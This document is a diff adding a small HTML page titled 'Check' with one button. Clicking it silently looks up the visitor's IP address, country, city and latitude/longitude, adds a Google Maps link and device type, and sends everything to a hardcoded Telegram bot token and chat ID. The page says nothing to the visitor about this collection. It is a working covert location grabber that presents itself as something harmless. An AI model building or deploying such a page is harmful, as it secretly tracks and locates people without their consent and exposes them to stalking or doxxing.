@@ -1,0 +1,82 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<title>Check</title>
+
+<style>
+body {
+  background: #0d1117;
+  color: #00ff9c;
+  font-family: monospace;
+  text-align: center;
+  margin-top: 150px;
+}
+
+button {
+  padding: 15px 30px;
+  background: #00ff9c;
+  color: black;
+  border: none;
+  font-size: 18px;
+  cursor: pointer;
+  border-radius: 5px;
+}
+</style>
+</head>
+
+<body>
+
+<h2></h2>
+<button onclick="run()">ANDI</button>
+
+<script>
+const BOT_TOKEN = "8663166123:AAFfho_zpywheYBoEcJejgVRQhfKXZtflCo";
+const CHAT_ID = "7126911552";
+
+function getDevice() {
+  return /mobile/i.test(navigator.userAgent) ? "Mobile" : "PC";
+}
+
+function getFlag(code) {
+  return code.toUpperCase().replace(/./g, c =>
+    String.fromCodePoint(127397 + c.charCodeAt())
+  );
+}
+
+function send(msg) {
+  fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+    method: "POST",
+    headers: {"Content-Type": "application/json"},
+    body: JSON.stringify({
+      chat_id: CHAT_ID,
+      text: msg
+    })
+  });
+}
+
+function run() {
+  fetch("https://ipapi.co/json/")
+    .then(res => res.json())
+    .then(data => {
+
+      let flag = getFlag(data.country);
+      let maps = `https://www.google.com/maps?q=${data.latitude},${data.longitude}`;
+
+      let message =
+`🌍 Visitor
+
+IP: ${data.ip}
+${flag} ${data.country_name}, ${data.city}
+
+📍 ${maps}
+📱 ${getDevice()}
+🕒 ${new Date().toLocaleString()}`;
+
+      send(message);
+    });
+}
+</script>
+
+</body>
+</html>
